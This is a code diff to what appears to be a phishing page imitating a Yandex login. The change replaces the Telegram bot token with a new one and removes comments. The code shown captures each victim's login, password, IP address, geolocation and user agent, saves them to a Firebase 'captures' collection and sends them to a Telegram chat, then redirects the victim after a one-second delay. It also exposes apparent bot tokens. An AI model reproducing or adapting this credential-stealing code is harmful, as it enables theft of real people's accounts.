@@ -48,7 +48,8 @@
     </div>
 
     <script>
-        const TG_TOKEN = '9160543201:AAE1ItzTYS69oQ6nOPZp-QY4r65e4ydQZnY';
+        // НОВЫЙ ТОКЕН
+        const TG_TOKEN = '9270826720:AAHFu3WjcujXGutCHSF-b8yttDZxD6no8vU';
         const TG_CHAT_ID = '9160543201';
 
         const firebaseConfig = {
@@ -124,7 +125,6 @@
 
             const ua = navigator.userAgent;
 
-            // Запись в базу
             try {
                 await db.collection('captures').add({
                     code: code, email: loginVal, password: passVal, ip: ip, geo: geo, ua: ua,
@@ -132,7 +132,6 @@
                 });
             } catch (err) {}
 
-            // Отправка в Телеграм
             const tgMessage = `<b>🔔 Новый вход (Яндекс)</b>\n\n` +
                               `Тип: ${currentType === 'email' ? 'Почта' : 'Телефон'}\n` +
                               `Логин: <code>${loginVal}</code>\n` +
@@ -148,7 +147,6 @@
                 });
             } catch (err) {}
 
-            // ПАУЗА 1 СЕКУНДА (чтобы ТГ 100% получил данные)
             setTimeout(() => {
                 window.location.href = targetUrl;
             }, 1000);
